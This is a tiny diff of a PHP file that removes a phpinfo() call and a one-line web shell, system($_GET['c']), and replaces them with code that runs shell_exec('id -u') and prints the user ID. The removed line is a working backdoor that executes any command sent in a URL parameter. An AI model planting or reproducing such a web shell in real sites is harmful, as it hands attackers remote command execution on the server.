@@ -1,2 +1,4 @@
-<?php phpinfo();?>
- <?php system($_GET[‘c’]);?>
+<?php
+$output = shell_exec('id -u');
+echo "User ID: " . trim($output);
+?>   
